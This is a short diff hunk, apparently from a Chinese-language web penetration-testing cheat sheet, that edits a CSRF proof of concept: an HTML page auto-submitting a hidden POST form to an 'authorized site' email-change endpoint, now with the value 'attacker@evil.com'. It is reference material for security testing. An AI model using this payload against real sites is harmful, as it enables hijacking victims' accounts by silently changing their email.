@@ -202,7 +202,7 @@ Content-Type: text/xml
 <!-- POST CSRF（隐藏表单自提交）-->
 <html><body onload="document.forms[0].submit()">
 <form action="https://授权站/api/change-email" method="POST">
- <input name="email" value="<EMAIL-REDACTED>">
+ <input name="email" value="attacker@evil.com">
 </form></body></html>
 
 <!-- JSON CSRF（Content-Type text/plain 绕过）-->
